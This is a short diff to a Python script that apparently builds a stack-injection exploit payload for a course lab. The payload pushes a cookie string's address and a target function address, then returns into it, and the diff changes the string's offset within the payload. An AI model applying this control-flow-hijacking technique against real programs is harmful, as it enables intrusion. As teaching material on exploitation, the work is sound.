@@ -28,7 +28,7 @@ parser.add_argument("--buffer-address", type=parse_integer, default=NORMAL_BUFFE
 parser.add_argument("--output", type=pathlib.Path, default=pathlib.Path("build/t04-rumble.hex"))
 args = parser.parse_args()
 
-string_offset = 32
+string_offset = 88
 string = f"{args.cookie:08X}".encode("ascii") + b"\x00"
 code = push(args.buffer_address + string_offset) + push(0) + push(RUMBLE) + b"\xc3"
 code = fill_to(code, string_offset)
